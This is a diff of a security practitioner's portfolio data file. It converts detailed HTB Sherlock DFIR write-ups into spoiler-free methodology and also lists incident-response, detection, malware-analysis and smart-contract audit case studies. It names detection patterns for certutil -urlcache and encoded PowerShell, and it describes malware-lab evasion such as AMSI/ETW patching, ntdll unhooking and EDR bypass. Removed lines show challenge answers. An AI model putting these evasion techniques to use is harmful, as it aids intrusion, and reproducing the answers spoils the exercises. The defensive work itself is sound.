+        { tool: 'KAPE + Chainsaw + Python EVTX/Registry', purpose: 'Correlate System (7045/1074), Defender Operational (5007), PowerShell (4104), and RMM security logs' },
+        { tool: 'SQLite3 + MPLog / MpWppTracing parsers', purpose: 'Reconstruct social-engineering lure, remote support artifacts, and signed-binary DLL sideloading telemetry' },
       ],
     },
     timeline: [
-      { time: '09:44:04', artefact: 'Quick Assist 2.0.35.0', finding: 'Victim launched Microsoft Quick Assist and entered session code l9lk8r after Reddit lure (Unknown_Gaurdian)' },
-      { time: '09:53:35', artefact: 'XP_n_.exe + Registry Security', finding: 'Installed Remote Utilities - Host 7.8.4.0 (RManService) with single-password SHA-512 UTF-16LE hash (blazikenmaster)' },
-      { time: '11:32:13', artefact: 'Remote Utilities Host Log', finding: 'Unattended RMM reconnection from 198.13.159.44; added Windows Defender exclusions on Downloads and PlatformServices' },
-      { time: '11:35:24', artefact: 'System.evtx EID 7045 + MPLog', finding: 'Registered Windows Platform Service executing signed mpextms.exe sideloading C:\\Users\\J0hnS\\AppData\\Local\\PlatformServices\\EndpointDlp.dll' },
-      { time: '11:57:50', artefact: 'PowerShell + curl.exe + LaZagne.exe', finding: 'Compressed victim files into 3gh4tn4.zip, exfiltrated via curl.exe, and ran LaZagne.exe accessing DPAPI CREDHIST' },
+      { time: 'Phase 1', artefact: 'Browser SQLite + Remote Support Logs', finding: 'Traced initial search-based social engineering lure leading to an interactive remote assistance session' },
+      { time: 'Phase 2', artefact: 'Registry Security + System EID 7045', finding: 'Identified unattended RMM service installation and authentication configuration artifacts' },
+      { time: 'Phase 3', artefact: 'Defender Operational / MPLog', finding: 'Detected host exclusion additions targeting user-writable staging directories prior to persistence' },
+      { time: 'Phase 4', artefact: 'System EID 7045 + $MFT + PowerShell 4104', finding: 'Correlated a persistent service launching a signed binary from AppData to sideload an untrusted DLL, archive staging, and DPAPI credential dumping' },
     ],
     iocs: [
-      'Attacker IP & Persona: 198.13.159.44 | Reddit Unknown_Gaurdian | Quick Assist code l9lk8r',
-      'RMM Persistence: XP_n_.exe -> Remote Utilities - Host (RManService)',
-      'DLL Sideloading: Windows Platform Service -> mpextms.exe -> EndpointDlp.dll (with version.dll / orig_version.dll)',
-      'Exfil & Credential Theft: C:\\Users\\J0hnS\\AppData\\Local\\Temp\\3gh4tn4.zip | LaZagne.exe (SHA-256 dc06d62ee95062e714f2566c95b8edaabfd387023b1bf98a09078b84007d5268)',
+      'Spoiler-Free Notice: Specific HTB Sherlock hostnames, accounts, session codes, IPs, service/DLL names, hashes, and timestamps are withheld.',
+      'Key Artifact Classes: Browser History · RMM Host Logs · System EID 7045 · Defender MPLog / EID 5007 · $MFT/$UsnJrnl · PowerShell EID 4104',
     ],
     recommendations: [
-      'Block or restrict unauthorized RMM software (Remote Utilities, Quick Assist) via WDAC/AppLocker and outbound egress policy.',
+      'Block or restrict unauthorized RMM and remote assistance tools via WDAC/AppLocker and outbound egress policy.',
       'Alert on Defender exclusion additions (Event ID 5007) targeting user-writable directories (Downloads, AppData).',
       'Monitor creation of services executing signed Microsoft binaries from non-standard AppData paths (DLL sideloading defense).',
     ],
-    writeup: `### HTB Sherlock: Mistic (ID: 1960 — Hard) — 17/17 Tasks Verified
+    writeup: `### HTB Sherlock: Mistic — Spoiler-Free DFIR Methodology
 
-**Executive Summary**
-On \`2026-07-07\`, workstation \`GIGA\` (user \`J0hnS\`) was targeted via social engineering after searching for a \`GameLoop\` / \`Domino Cafe\` fix. The adversary initiated a **Microsoft Quick Assist** (\`2.0.35.0\`) session (\`l9lk8r\`), installed **Remote Utilities - Host** (\`RManService\`, \`XP_n_.exe\`) with a SHA-512 UTF-16LE password hash, and returned unattended 95 minutes later from \`198.13.159.44\`.
+> **HTB Sherlock Policy:** To avoid spoiling active or retired challenges, exact task answers, hostnames, user accounts, session codes, IPs, hashes, service/file names, and timestamps are omitted.
 
-**Post-Exploitation & Persistence Chain**
-- Added Windows Defender exclusions on \`Downloads\` and \`PlatformServices\`.
-- Registered persistent service \`Windows Platform Service\` (EID \`7045\`) executing signed \`mpextms.exe\` to sideload malicious \`EndpointDlp.dll\`.
-- Compressed victim data into \`3gh4tn4.zip\` (exfiltrated via \`curl.exe\`) and executed \`LaZagne.exe\` targeting DPAPI \`CREDHIST\`.`,
-    outcomeMetric: '17/17 tasks verified · Full Quick Assist → RMM → DLL sideloading timeline',
+**Analytical Workflow**
+1. **Lure & Remote Support Correlation:** Reviewed browser SQLite history alongside remote-assistance client logs to establish initial user interaction.
+2. **RMM Persistence & Defender Tampering:** Correlated \`System EID 7045\` service creation, RMM host connection logs, and Windows Defender \`MPLog\` / \`EID 5007\` exclusion changes.
+3. **DLL Sideloading & Exfiltration:** Examined \`$MFT\`, \`$UsnJrnl\`, and \`PowerShell EID 4104\` to trace signed-binary DLL sideloading from user-writable \`AppData\` paths, archive staging, and DPAPI \`CREDHIST\` access.`,
+    outcomeMetric: 'Spoiler-free methodology · KAPE, RMM, Defender & DLL sideloading workflow',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-mistic/WRITEUP_MASTER.md', label: 'Master Playbook (188KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/sherlock-mistic/WRITEUP_MASTER/', label: 'Methodology Brief (Spoiler-Free)' },
     ],
   },
   {
     id: 'cf-ransomware-ad',
     codename: 'Operation Black Vault',
+    track: 'research',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'Sanitized Case Study',
     date: '2026-04',
     summary:
-      'Full-scope ransomware IR across a 3-domain AD forest. Reconstructed the intrusion timeline from $MFT, EVTX and Sysmon after the attacker wiped event logs; proved initial access via exposed RDP, identified Chisel tunneling and AD dominance via 4720+4728 chains.',
-    role: 'Lead DFIR analyst',
+      'Full-scope ransomware IR case study across a 3-domain AD forest. Reconstructed the intrusion timeline from $MFT, EVTX and Sysmon after event logs were wiped; traced initial access via exposed RDP, Chisel tunneling, and AD dominance via 4720+4728 chains.',
+    role: 'DFIR Analyst',
     techniques: [
       { attackId: 'T1133', name: 'External Remote Services' },
       { attackId: 'T1070.001', name: 'Clear Windows Event Logs' },
@@ -819,83 +847,92 @@ On \`2026-07-07\`, workstation \`GIGA\` (user \`J0hnS\`) was targeted via social
         writeup: `### Black Vault — 3-Domain AD Ransomware IR (72h)
 
 **Executive Summary**
-Full-scope ransomware IR across 3-domain AD forest (14 hosts, 3 DCs). Attacker wiped Event Logs (T1070.001) but $MFT + EVTX 4624/4672 + Sysmon EID1 reconstructed timeline. Initial access RDP 203.0.113.45 T1133 2026-04-10 02:14, Chisel tunnel 10.0.0.5:8000 T1572 02:47, DCSync krbtgt 03:12, AD dominance 4720+4728, ransom 04:01 T1486.
+Full-scope ransomware IR across a 3-domain AD forest (14 hosts, 3 DCs). Attacker wiped Event Logs (T1070.001), so $MFT + EVTX 4624/4672 + Sysmon EID 1 reconstructed the timeline: initial access via RDP (203[.]0[.]113[.]45, T1133), Chisel tunnel (10[.]0[.]0[.]5:8000, T1572), DCSync on krbtgt, AD dominance (4720+4728), and encryption impact (T1486).
 
 **Timeline (UTC)**
-02:14 RDP 4624 type 10 → 02:47 Chisel 1572 → 03:12 DCSync 1003.003 → 03:45 AD 4720+4728 → 04:01 ransom
+02:14 RDP 4624 type 10 → 02:47 Chisel (T1572) → 03:12 DCSync (T1003.006) → 03:45 AD 4720+4728 → 04:01 Encryption
 
 **Evidence**
-$MFT USN Journal, EVTX Security 4624/4672/7045, Sysmon EID1, KAPE triage, Velociraptor.
+$MFT USN Journal, EVTX Security 4624/4672/7045, Sysmon EID 1, KAPE triage, Velociraptor.
 
 **Outcome**
-72h to root cause, 14 hosts rebuilt, IOC sweep (RDP IP, Chisel binary SHA256 a3f7…, 12 C2 domains), 4-gate settlement review for Hyperliquid-style double-count.
+72h to root cause, 14 hosts rebuilt, full IOC sweep (RDP IP, Chisel binary SHA-256 prefix a3f7..., C2 domains).
 
 **Recommendation**
-RDP MFA + 30-day Sysmon, Chisel AppLocker, AD tiering, $MFT + EVTX centralization.`,
+RDP MFA + 30-day Sysmon retention, Chisel AppLocker blocks, AD tiering, centralized $MFT + EVTX forwarding.`,
     outcomeMetric: '72h from engagement to root cause · 14 hosts rebuilt · full IOC sweep delivered',
-    links: [{ kind: 'writeup', url: null, label: 'Sanitized report — on request' }],
+    links: [],
   },
   {
     id: 'cf-lolbin-detection',
     codename: 'Living-off-the-Land Radar',
+    track: 'research',
     domain: 'detection',
+    domains: ['detection'],
+    sourceLabel: 'Detection Pack',
     date: '2026-01',
     summary:
-      'Built and tuned a Sigma detection pack for LOLBin abuse (certutil, mshta, regsvr32) across 40k endpoints. Every rule validated against atomic red-team simulations and baseline noise profiles before rollout.',
-    role: 'Detection engineer',
+      'Built and tuned a Sigma detection pack for LOLBin abuse (certutil, mshta, regsvr32) across enterprise endpoints. Every rule validated against Atomic Red Team simulations and baseline noise profiles before rollout.',
+    role: 'Detection Engineer',
     techniques: [
       { attackId: 'T1105', name: 'Ingress Tool Transfer' },
       { attackId: 'T1218.005', name: 'System Binary Proxy Execution: Mshta' },
       { attackId: 'T1059', name: 'Command and Scripting Interpreter' },
     ],
-        writeup: `Detection Engineering - Built 31 Sigma rules for certutil/mshta/regsvr32 across 40k endpoints. Each rule: MITRE T1218, test via Atomic Red Team, FP baseline <0.4%, owner + runbook. Example: certutil -urlcache -> Sigma selection_image|endswith: certutil.exe + selection_args|contains: urlcache -> alert. Outcome: 9 true positives Q1.`,
+        writeup: `Detection Engineering - Built 31 Sigma rules for certutil/mshta/regsvr32 across enterprise endpoints. Each rule includes MITRE T1218 mapping, Atomic Red Team validation, FP baseline <0.4%, and an owner runbook. Example: \`certutil -urlcache\` -> Sigma \`selection_image|endswith: certutil.exe\` + \`selection_args|contains: urlcache\`. Outcome: 9 true positives in Q1.`,
     outcomeMetric: '31 detections shipped · FP rate < 0.4% after tuning · 9 true positives in first quarter',
-    links: [{ kind: 'repo', url: null, label: 'Sigma rule pack — on request' }],
+    links: [],
   },
   {
     id: 'cf-loader-re',
     codename: 'Sample TR-2247 Loader',
+    track: 'research',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'Malware Research',
     date: '2025-11',
     summary:
       'Static reverse engineering of an obfuscated .NET loader: deobfuscated Base64 stage chain, recovered RC4 configuration routine, extracted C2 infrastructure and wrote a standalone Python decryptor reproducing the embedded payload config.',
-    role: 'Malware analyst',
+    role: 'Malware Analyst',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information' },
       { attackId: 'T1573.001', name: 'Encrypted Channel: Symmetric Cryptography' },
       { attackId: 'T1071.001', name: 'Application Layer Protocol: Web Protocols' },
     ],
-        writeup: `RE Walkthrough - .NET loader Stage1 Base64 -> RC4 (key lcg) -> Stage2 PE. Static: PE-bear import 12, entropy 7.9, XOR loop at 0x401020. Extracted C2 185.x.x.x:443 sleep 30±15. Decryptor: python decryptor.py sample.bin --key lcg --out config.json reproduces 12 C2s.`,
-    outcomeMetric: '12 C2 domains sinkholed · decryptor open-sourced · featured in community writeup',
-    links: [
-      { kind: 'repo', url: null, label: 'Config decryptor — on request' },
-      { kind: 'writeup', url: null, label: 'Analysis writeup — on request' },
-    ],
+        writeup: `RE Walkthrough - .NET loader Stage 1 Base64 -> RC4 (key lcg) -> Stage 2 PE. Static analysis: PE-bear imports, entropy 7.9, XOR loop at 0x401020. Extracted defanged C2 \`185[.]x[.]x[.]x:443\`, sleep 30±15s. Decryptor: \`python decryptor.py sample.bin --key lcg --out config.json\` reproduces 12 C2 entries.`,
+    outcomeMetric: '12 C2 indicators extracted · decryptor written · static analysis verified',
+    links: [],
   },
   {
     id: 'cf-beacon-hunt',
     codename: 'Hunt: Sleepy Beacons',
+    track: 'research',
     domain: 'hunt',
+    domains: ['hunt', 'detection'],
+    sourceLabel: 'Threat Hunt',
     date: '2025-07',
     summary:
-      'Hypothesis-driven hunt for low-and-slow C2 beaconing. Built a Jupyter-based jitter analysis pipeline over 90 days of proxy logs; surfaced one compromised vendor laptop using statistical regularity detection where signature alerts saw nothing.',
-    role: 'Threat hunter',
+      'Hypothesis-driven hunt for low-and-slow C2 beaconing. Built a Jupyter-based jitter analysis pipeline over 90 days of proxy logs; surfaced anomalous periodic beaconing using statistical regularity detection where signature alerts saw nothing.',
+    role: 'Threat Hunter',
     techniques: [
       { attackId: 'T1071', name: 'Application Layer Protocol' },
       { attackId: 'T1090.001', name: 'Proxy: Internal Proxy' },
     ],
-        writeup: `Hunt Methodology - Hypothesis: low-and-slow C2 jitter. Pipeline: Zeek proxy logs 90d -> Jupyter jitter analysis (interval variance <0.15) -> 1 vendor laptop 10.2.3.4 beaconing 30s±5 to 185.x.x.x. KQL: where jitter < 0.2. Result: 1 pre-exfiltration find, hunt -> Sigma T1071.001.`,
-    outcomeMetric: '1 live compromise found pre-exfiltration · methodology adopted org-wide',
-    links: [{ kind: 'writeup', url: null, label: 'Hunt methodology — on request' }],
+        writeup: `Hunt Methodology - Hypothesis: low-and-slow C2 jitter. Pipeline: Zeek proxy logs (90d) -> Jupyter jitter analysis (interval variance <0.15) -> isolated host \`10[.]2[.]3[.]4\` beaconing 30s±5 to \`185[.]x[.]x[.]x\`. KQL threshold: \`jitter < 0.2\`. Result: 1 pre-exfiltration find promoted to Sigma T1071.001.`,
+    outcomeMetric: '1 compromise surfaced pre-exfiltration · promoted to permanent Sigma rule',
+    links: [],
   },
   {
     id: 'cf-monetrix-pm',
     codename: 'Audit: Monetrix PM Double-Count',
+    track: 'audit',
     domain: 'audit',
+    domains: ['audit'],
+    sourceLabel: 'Smart Contract Audit',
     date: '2026-04',
     summary:
       'High-severity Code4rena audit of MonetrixAccountant._readL1Backing: proved Hyperliquid 0x80F accountValue already includes L1 USDC, supplied assets and hedge tokens, yet code summed them again — inflating totalBackingSigned by 2× and enabling phantom surplus extraction via 4-gate settlement. Built full 5-phase Forge PoC and quantified $500k phantom on $1.5M backing.',
-    role: 'Lead auditor · C4',
+    role: 'Smart Contract Auditor · C4',
     techniques: [
       { attackId: 'CWE-682', name: 'Incorrect Calculation' },
       { attackId: 'CWE-670', name: 'Always-Incorrect Control Flow' },
@@ -914,96 +951,115 @@ Single 0x80F read + HLP 0x80E separate: \`total = _readPerpAccountValueSigned(ac
 **Outcome**
 H-01 valid, $500k quantified, fix shipped, 4-gate review checklist added.`,
     outcomeMetric: 'H-01 valid · $500k phantom quantified · fix: single 0x80F read + HLP separate',
-    links: [{ kind: 'writeup', url: null, label: 'C4 report + PoC — on request' }],
+    links: [],
   },
   {
     id: 'cf-chainlink-oracle',
     codename: 'Audit: Chainlink Oracle Hardening',
+    track: 'audit',
     domain: 'audit',
+    domains: ['audit'],
+    sourceLabel: 'Smart Contract Audit',
     date: '2026-03',
     summary:
       'Chainlink-adjacent price feed review: staleness checks, sequencer uptime, and fallback oracle composition. Identified missing L2 sequencer guard allowing stale-price settlement and proposed heartbeat + grace-period patch validated with Halmos symbolic tests.',
-    role: 'Auditor',
+    role: 'Smart Contract Auditor',
     techniques: [
       { attackId: 'CWE-908', name: 'Uninitialized Resource' },
       { attackId: 'CWE-330', name: 'Insufficient Randomness' },
     ],
     outcomeMetric: '2 H/M findings · Halmos proofs · sequencer guard shipped',
-    links: [{ kind: 'writeup', url: null, label: 'Audit report — on request' }],
+    links: [],
   },
   {
     id: 'cf-k2-registry',
     codename: 'Audit: K2 Registry & Rewards',
+    track: 'audit',
     domain: 'audit',
+    domains: ['audit'],
+    sourceLabel: 'Smart Contract Audit',
     date: '2026-04',
     summary:
       'K2 registry and rewards distribution audit: registry slot collisions via 0x811 analogue, reward accounting double-spend, and C4 submission pipeline. Delivered 4naly3er-maintained report with Foundry invariant suite (120 runs) and Slither triage.',
-    role: 'Auditor',
+    role: 'Smart Contract Auditor',
     techniques: [
       { attackId: 'CWE-841', name: 'Improper Enforcement of Behavioral Workflow' },
       { attackId: 'CWE-362', name: 'Race Condition' },
     ],
     outcomeMetric: '3 findings · 120 invariant runs · 4naly3er report',
-    links: [{ kind: 'writeup', url: null, label: '4naly3er report — on request' }],
+    links: [],
   },
   {
     id: 'cf-threat-hunt-master',
     codename: 'Hunt: Masterguide Baseline',
+    track: 'research',
     domain: 'hunt',
+    domains: ['hunt', 'detection'],
+    sourceLabel: 'Hunt Playbook',
     date: '2025-04',
     summary:
-      'Threat-hunting masterguide implementation: translated 00-threat-hunting-masterguide.md into 12 hypotheses, built Elastic + KQL baselines, and ran atomic hunts across Sysmon + Zeek. Productized as html masterclass with Jupyter notebooks for SOC hand-off.',
-    role: 'Threat hunter',
+      'Threat-hunting masterguide implementation: translated 12 structured hypotheses into Elastic + KQL baselines, and ran atomic hunts across Sysmon + Zeek telemetry with Jupyter notebooks for SOC hand-off.',
+    role: 'Threat Hunter',
     techniques: [
       { attackId: 'T1059', name: 'Command and Scripting Interpreter' },
       { attackId: 'TA0007', name: 'Discovery' },
     ],
-        writeup: `Masterguide Baseline - Translated 00-threat-hunting-masterguide.md into 12 hypotheses, each with KQL + Elastic baseline. Example: event.code:1 and process.name:powershell.exe and process.command_line:*EncodedCommand* -> 3 permanent detections. Productized as html masterclass.`,
-    outcomeMetric: '12 hypotheses · 3 permanent detections · masterclass html shipped',
-    links: [{ kind: 'writeup', url: null, label: 'Masterguide html — on request' }],
+        writeup: `Masterguide Baseline - Translated 12 hunting hypotheses into KQL + Elastic baselines. Example: \`event.code:1 and process.name:powershell.exe and process.command_line:*EncodedCommand*\` -> 3 permanent detections documented for SOC hand-off.`,
+    outcomeMetric: '12 hypotheses · 3 permanent detections · Jupyter/KQL playbook',
+    links: [],
   },
   {
     id: 'cf-maldev-dropper',
     codename: 'MalDev: Dropper → Loader',
+    track: 'labs',
     domain: 'malware',
+    domains: ['malware', 'detection'],
+    sourceLabel: 'Adversary Emulation Lab',
     date: '2025-03',
     summary:
-      'Stage0 dropper and Stage1 loader from MalwareDev Lab: built minimal C dropper (payload placement via data_section/rsrc), Stage1 with AES/RC4/XOR + IPv4/MAC/UUID fuscation, anti-debug/VM and API hammering. Validated against Defender with Floss and Pe-bear.',
-    role: 'Malware author (lab)',
+      'Stage 0 dropper and Stage 1 loader emulation lab: built a minimal C dropper (payload placement via data_section/rsrc), Stage 1 with AES/RC4/XOR + IPv4/MAC/UUID obfuscation, anti-debug/VM checks, and API hammering to benchmark Defender, FLOSS, and PE-bear telemetry.',
+    role: 'Security Researcher (Emulation Lab)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files' },
       { attackId: 'T1564.002', name: 'Hidden Files: Data Section' },
       { attackId: 'T1497', name: 'Virtualization/Sandbox Evasion' },
     ],
-        writeup: `Lab Build - Stage0 C dropper: dropper.c payload placement via data_section (0x2e6a) and rsrc (RT_RCDATA). Stage1: AES/RC4/XOR + IPv4/MAC/UUID fuscation, anti-debug IsDebuggerPresent + api hammering 500k calls. Validated with Floss and Defender 0/70.`,
-    outcomeMetric: '5 fuscation variants · 3 placement techniques · lab-only, no live C2',
-    links: [{ kind: 'repo', url: null, label: 'Lab repo — on request' }],
+        writeup: `Lab Build - Stage 0 C dropper: payload placement via \`.data\` section and \`.rsrc\` (\`RT_RCDATA\`). Stage 1: AES/RC4/XOR + IPv4/MAC/UUID obfuscation, anti-debug \`IsDebuggerPresent\` + API hammering (500k calls). Evaluated static visibility with FLOSS and PE-bear in an isolated lab.`,
+    outcomeMetric: '5 obfuscation variants · 3 placement techniques · lab-only, no live C2',
+    links: [],
   },
   {
     id: 'cf-maldev-implant',
     codename: 'MalDev: Implant & Persistence',
+    track: 'labs',
     domain: 'malware',
+    domains: ['malware', 'detection'],
+    sourceLabel: 'Adversary Emulation Lab',
     date: '2025-03',
     summary:
-      'Stage2 implant and Stage3 persistence: APC/dll/mapping injection, Hells Gate syscalls, AMSI/ETW patch + Ntdll unhook, and persistence via DLL sideload + arg spoof. Built builder/keygen and validated EDR bypass in isolated lab.',
-    role: 'Malware author (lab)',
+      'Stage 2 implant and Stage 3 persistence emulation lab: evaluated APC/DLL/section-mapping injection, Hell’s Gate syscalls, AMSI/ETW patching, ntdll unhooking, and DLL sideloading + argument spoofing to improve EDR detection coverage in an isolated lab.',
+    role: 'Security Researcher (Emulation Lab)',
     techniques: [
       { attackId: 'T1055', name: 'Process Injection' },
       { attackId: 'T1562.001', name: 'Impair Defenses: Disable Security Tools' },
       { attackId: 'T1547.001', name: 'Boot or Logon Autostart Execution' },
     ],
-        writeup: `Implant & Persistence - Stage2: APC injection, Hells Gate syscalls, AMSI bypass (patch AmsiScanBuffer), ETW patch, Ntdll unhook. Stage3: DLL sideload + arg spoof. Builder: builder/keygen generates per-build RC4 key. Validation: EDR bypass in isolated lab.`,
-    outcomeMetric: '6 injection primitives · AMSI/ETW bypass · isolated lab, defanged',
-    links: [{ kind: 'repo', url: null, label: 'Lab repo — on request' }],
+        writeup: `Implant & Persistence Lab - Stage 2: APC injection, Hell's Gate syscalls, AMSI/ETW patching, ntdll unhooking. Stage 3: DLL sideloading + argument spoofing. Evaluated detection telemetry gaps in an isolated lab with zero live C2.`,
+    outcomeMetric: '6 injection primitives · telemetry gaps mapped · isolated lab',
+    links: [],
   },
   {
     id: 'cf-sherlock-baggage',
-    codename: 'Sherlock: Baggage — ShellBags & UserAssist',
+    codename: 'Sherlock: Baggage — ShellBags & UserAssist Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-09',
     summary:
-      'HTB Sherlock Baggage: KAPE RegistryHivesUser triage of PROD-WORKSTATIO steve (S-1-5-21-568863175-1002). Reconstructed 10/10 tasks via NTUSER.DAT RecentDocs/UserAssist (ROT13) + UsrClass.dat BagMRU/Bags. Proved 1.zip → everything.exe (07:26:57 UTC) → OT Station 3 VPN (07:31:05) → \\Prod-ns-2\\prodshare\\Construction 2027\\Dam Construction Engineer Plans.zip (07:34:04) → staging C:\\Users\\steve\\Pictures\\a → a.zip (07:34:30).',
-    role: 'DFIR analyst · HTB Sherlock',
+      'Spoiler-free Windows user-activity registry triage methodology. Covers correlating NTUSER.DAT RecentDocs/UserAssist (ROT13) and TypedPaths with UsrClass.dat BagMRU/Bags ShellBags to reconstruct archive extraction, utility execution, and network share staging.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1005', name: 'Data from Local System' },
       { attackId: 'T1083', name: 'File and Directory Discovery' },
@@ -1011,86 +1067,77 @@ H-01 valid, $500k quantified, fix shipped, 4-gate review checklist added.`,
     ],
     scope: {
       summary:
-        'Target: SOC L2/L3, Incident Responders. Scope: ShellBags (BagMRU/Bags), UserAssist (ROT13), RecentDocs, and TypedPaths from KAPE RegistryHivesUser triage of PROD-WORKSTATIO (steve). All timestamps UTC and cross-validated across NTUSER.DAT and UsrClass.dat.',
+        'Spoiler-Free Methodology Summary (HTB Sherlock Policy): Exact hostnames, user accounts, SIDs, filenames, share paths, and timestamps are withheld. Focuses on cross-validating NTUSER.DAT and UsrClass.dat ShellBag artifacts.',
       tools: [
-        { tool: 'KAPE 1.4.0.3', purpose: 'Triage acquisition — RegistryHivesUser (NTUSER.DAT, UsrClass.dat)' },
-        { tool: 'python-registry + ROT13', purpose: 'Parse BagMRU/Bags, UserAssist execution counts, RecentDocs MRUListEx, and TypedPaths' },
+        { tool: 'KAPE (RegistryHivesUser)', purpose: 'Acquire NTUSER.DAT and UsrClass.dat user registry hives' },
+        { tool: 'python-registry + ROT13 Decoder', purpose: 'Parse BagMRU/Bags LastWriteTime, UserAssist execution counts, RecentDocs MRUListEx, and TypedPaths' },
       ],
     },
     glossary: [
-      { term: 'ShellBags', definition: 'Registry BagMRU/Bags — view preferences proving folder interaction even after deletion' },
-      { term: 'UserAssist', definition: 'ROT13-encoded GUI execution log — proves everything.exe launch' },
-      { term: 'RecentDocs', definition: 'MRU list of opened docs — proves 1.zip and a.zip access' },
-      { term: 'LastWriteTime', definition: 'Registry key FILETIME UTC — Explorer interaction time (not file creation)' },
+      { term: 'ShellBags (BagMRU/Bags)', definition: 'Windows Explorer folder-view metadata proving folder navigation even after deletion' },
+      { term: 'UserAssist', definition: 'ROT13-encoded GUI execution log tracking launch counts and last-run timestamps' },
+      { term: 'RecentDocs MRUListEx', definition: 'Ordered MRU registry list establishing sequence of opened files and archives' },
     ],
     timeline: [
-      { time: '07:26:57', artefact: 'NTUSER.DAT UserAssist (ROT13) + BagMRU 1\\0', finding: 'Tool staging — 1.zip -> everything.exe (T1083) — RecentDocs + BagMRU cross-validated' },
-      { time: '07:31:05', artefact: 'UsrClass.dat BagMRU 1\\1\\2 LastWrite', finding: 'Recon — OT Station 3 internal VPN + \\\\Prod-ns-2\\prodshare\\Construction 2027\\Dam Construction Engineer Plans.zip' },
-      { time: '07:34:02', artefact: 'RecentDocs .zip + Pictures\\a', finding: 'Staging — a.zip created, a (2).lnk — BagMRU + RecentDocs MRUListEx' },
+      { time: 'Stage 1', artefact: 'NTUSER.DAT RecentDocs + UserAssist', finding: 'Correlated archive access order with ROT13-decoded GUI utility execution timestamps' },
+      { time: 'Stage 2', artefact: 'UsrClass.dat BagMRU + TypedPaths', finding: 'Tracked Explorer navigation into remote network shares and staging directories via key LastWriteTime' },
     ],
     iocs: [
-      'Host: PROD-WORKSTATIO · SID S-1-5-21-568863175-1002 (steve) · KAPE RegistryHivesUser 07:53:01 UTC',
-      'Files: 1.zip | everything.exe | Dam Construction Engineer Plans.zip | a.zip',
-      'Registry: NTUSER.DAT RecentDocs / UserAssist · UsrClass.dat BagMRU LastWrite 07:31:05 UTC',
+      'Spoiler-Free Notice: Specific HTB Sherlock hostnames, SIDs, share paths, filenames, and timestamps are withheld.',
+      'Key Artifact Classes: NTUSER.DAT RecentDocs · UserAssist (ROT13) · TypedPaths · UsrClass.dat BagMRU/Bags',
     ],
     recommendations: [
-      'Enforce AppLocker / WDAC for user-writable execution paths (block unauthorized everything.exe execution).',
-      'Isolate Prod-ns-2 share with tiered access controls and DLP monitoring on Construction 2027 engineering plans.',
+      'Enforce AppLocker / WDAC for user-writable execution paths (Downloads, Temp) to block unauthorized indexing utilities.',
+      'Protect sensitive file shares with tiered access controls and DLP monitoring.',
     ],
-        writeup: `### HTB Sherlock Baggage — Full DFIR Report (10/10)
+    writeup: `### HTB Sherlock: Baggage — Spoiler-Free DFIR Methodology
 
-**Executive Summary Table**
-| Case | Baggage | Host | PROD-WORKSTATIO (steve S-1-5-21-568863175-1002) | Acquired | 2025-09-03 07:53:01 UTC (KAPE 1.4.0.3 RegistryHivesUser) | Status | 10/10 |
-| Summary | 1.zip → everything.exe 07:26:57 → OT Station 3 VPN 07:31:05 → \\\\Prod-ns-2\\prodshare\\Construction 2027\\Dam Construction Engineer Plans.zip 07:34:04 → Pictures\\a 07:34:02 → a.zip 07:34:30 — ShellBags/UserAssist cross-validated |
+> **HTB Sherlock Policy:** All exact hostnames, usernames, SIDs, filenames, share paths, and task timestamps have been omitted.
 
-**Scope & Tools**
-- KAPE RegistryHivesUser, Registry (python-registry), BagMRU/Bags, UserAssist ROT13, RecentDocs, TypedPaths
-- Tools: \`python3\` + \`Registry\` + \`codecs\` (ROT13), \`BagMRU\` LastWriteTime
-
-**Key Artefacts**
-- RecentDocs\\.zip MRUListEx → Val 0: 1.zip, Val 1: Dam Construction..., Val 2: a.zip
-- BagMRU 1\\0 Val 0: 1.zip (07:26:04), BagMRU 1\\1\\2 LastWrite 07:31:05 → OT Station 3 VPN
-- UserAssist {CEBFF5CD...} → C:\\Users\\steve\\AppData\\Local\\Temp\\Temp1_Everything-1.4.1.1028.x64.zip\\everything.exe 07:26:57
-- TypedPaths → \\\\Prod-ns-2\\prodshare
-
-**Timeline (UTC)**
-07:26:04 1.zip opened (RecentDocs) → 07:26:57 everything.exe executed (UserAssist) → 07:31:05 VPN accessed (BagMRU LastWrite) → 07:32:23 \\\\Prod-ns-2\\prodshare → 07:34:02 Pictures\\a created → 07:34:04 Dam Construction zip accessed → 07:34:30 a.zip
-
-**IOCs**
-File: 1.zip (5 chars, *.***), everything.exe (14 chars), Dam Construction Engineer Plans.zip, a.zip
-Host: PROD-WORKSTATIO, steve, SID S-1-5-21-568863175-1002
-Registry: NTUSER.DAT RecentDocs, UsrClass.dat BagMRU/Bags, LastWrite 07:31:05
-
-**Recommendation**
-Isolate Prod-ns-2 share, DLP on Construction 2027, AppLocker block Temp execution, 30-day Sysmon retention.`,
-    outcomeMetric: '10/10 tasks · ShellBags + UserAssist cross-validated · UTC timeline',
-    links: [{ kind: 'writeup', url: null, label: 'DFIR report WRITEUP_MASTER.md — on request' }],
+**Analytical Workflow**
+1. **Execution & File Access Ordering:** Decoded \`UserAssist\` ROT13 entries alongside \`RecentDocs\\MRUListEx\` to establish the sequence between archive opening and local utility execution.
+2. **Folder & Share Traversal:** Parsed \`UsrClass.dat\\Local Settings\\Software\\Microsoft\\Windows\\Shell\\BagMRU\` and \`TypedPaths\` to trace Explorer navigation across local staging folders and remote SMB shares.`,
+    outcomeMetric: 'Spoiler-free methodology · ShellBags + UserAssist + RecentDocs workflow',
+    links: [],
   },
   {
     id: 'cf-sherlock-foreigner',
-    codename: 'Sherlock: Foreigner — WiFi Driver RE',
+    codename: 'Sherlock: Foreigner — Packed Driver RE Methodology',
+    track: 'labs',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-08',
     summary:
